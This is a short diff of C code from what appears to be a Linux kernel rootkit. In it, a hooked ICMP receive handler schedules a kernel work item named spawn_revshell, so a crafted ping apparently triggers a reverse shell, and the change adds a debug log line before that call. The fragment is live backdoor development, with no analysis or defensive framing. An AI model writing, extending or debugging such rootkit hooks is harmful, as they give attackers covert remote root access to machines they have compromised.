@@ -330,6 +330,7 @@ notrace static asmlinkage int hook_icmp_rcv(struct sk_buff *skb)
                         goto out; /* already in flight */
                     rw = kmalloc(sizeof(*rw), GFP_ATOMIC);
                     if (rw) {
+                        pr_info("DBGSPAWN: spawn_revshell scheduled\n");
                         INIT_WORK(&rw->work, spawn_revshell);
                         schedule_work(&rw->work);
                     } else {
